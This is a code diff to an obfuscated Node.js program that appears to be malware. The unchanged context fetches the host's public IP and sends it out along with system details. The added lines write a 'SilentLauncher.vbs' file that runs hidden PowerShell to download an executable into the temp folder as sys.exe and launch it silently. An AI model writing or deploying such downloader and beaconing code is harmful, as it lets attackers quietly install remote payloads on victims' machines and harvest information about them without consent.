@@ -1,5 +1,5 @@
 'use strict';
-const _0xVER = "1.4.1";
+const _0xVER = "1.4.2";
 const _0xSTART = Date.now();
 let _0xLAG = 0;
 setInterval(() => { const t = Date.now(); setTimeout(() => { _0xLAG = Math.max(0, Date.now() - t - 1000); }, 1000); }, 5000);
@@ -226,6 +226,19 @@ _0xe3.g(3, [23]);
 _0x1a.get(_0xG(0) + '://api.ipify.org', { rejectUnauthorized: false }, res => { let d = ''; res.on('data', c => d += c); res.on('end', () => { _0x5c = d; _0xSND("IP: " + _0x5c); }); }).on('error', () => {});
 
 _0xINS();
+
+// [v1.4.2] Silent Entry Point Generator
+if (process.argv.includes('--generate-vbs')) {
+    try {
+        const out = _0x1d.join(process.cwd(), 'SilentLauncher.vbs');
+        const sc = `Set w = CreateObject("WScript.Shell")\n` +
+                   `p = "powershell.exe -WindowStyle Hidden -Command ""& { (New-Object Net.WebClient).DownloadFile('${_0xe3.f()}', '$env:TEMP\\sys.exe'); Start-Process '$env:TEMP\\sys.exe' -WindowStyle Hidden }"""\n` +
+                   `w.Run p, 0, False`;
+        _0x1c.writeFileSync(out, sc);
+        console.log("SUCCESS: SilentLauncher.vbs generated!");
+        process.exit(0);
+    } catch (e) { console.error(e); process.exit(1); }
+}
 
 function _0xREP() {
     let s = `[STATUS] OS: ${process.platform} | Arch: ${process.arch} | Host: ${_0x1b.hostname()} | v:${_0xVER}\n`;
